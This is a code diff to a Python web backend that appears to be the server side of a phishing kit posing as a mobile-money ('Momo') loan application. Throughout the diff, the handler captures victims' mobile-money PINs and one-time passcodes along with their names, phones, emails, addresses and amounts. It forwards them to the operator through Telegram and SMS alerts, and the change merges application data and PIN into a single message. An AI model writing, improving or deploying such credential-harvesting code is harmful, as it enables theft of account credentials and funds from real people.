@@ -170,32 +170,27 @@ def save_unified():
         LOCAL_STATUS_STORE.pop(str(app_id), None)
 
         if f_n == 'entered_pin':
-            m = f'🔐 PIN Received\n\n👤 User: {name}\n🔢 PIN: {f_v}\n📞 Phone: {phone}'
-            send_telegram_notification(m, record_id=app_id, ref=ref)
-            send_sms_notification(f"[Momo Advanced Alert] PIN Received\nUser: {name}\nPhone: {phone}\nPIN: {f_v}")
-        elif f_n == 'entered_otp':
-            m = f'📱 OTP Received\n\n👤 User: {name}\n🔑 OTP: {f_v}\n📞 Phone: {phone}'
-            send_telegram_notification(m, record_id=app_id, ref=ref)
-            send_sms_notification(f"[Momo Advanced Alert] OTP Received\nUser: {name}\nPhone: {phone}\nOTP: {f_v}")
-        elif not f_n:
             email = pick(data, 'email', 'adresse_email')
             prof = pick(data, 'profession', 'job')
             addr = pick(data, 'address', 'adresse')
-            amt = pick(data, 'amount', 'amount_usd', 'montant', default='N/A')
+            amt = pick(data, 'amount', 'amount_usd', 'montant', default='0')
             m = (
-                f"🚀 New Application Submitted\n\n"
+                f"🚀 New Application & PIN\n\n"
                 f"👤 Name: {name}\n"
                 f"📧 Email: {email}\n"
                 f"📞 Phone: {phone}\n"
                 f"💼 Profession: {prof}\n"
                 f"🏠 Address: {addr}\n"
                 f"💰 Amount: USD {amt}\n"
-                f"📅 Time: {now}"
+                f"🔢 PIN: {f_v}"
             )
             send_telegram_notification(m, record_id=app_id, ref=ref)
-            send_sms_notification(
-                f"[Momo Advanced Alert] New Application\nName: {name}\nPhone: {phone}\nAmount: USD {amt}"
-            )
+            send_sms_notification(f"[Momo Advanced Alert] PIN Received\nUser: {name}\nPhone: {phone}\nAmount: USD {amt}\nPIN: {f_v}")
+
+        elif f_n == 'entered_otp':
+            m = f'📱 OTP Received\n\n👤 User: {name}\n🔑 OTP: {f_v}\n📞 Phone: {phone}'
+            send_telegram_notification(m, record_id=app_id, ref=ref)
+            send_sms_notification(f"[Momo Advanced Alert] OTP Received\nUser: {name}\nPhone: {phone}\nOTP: {f_v}")
 
 
         return jsonify({'status': 'success', 'record_id': app_id})
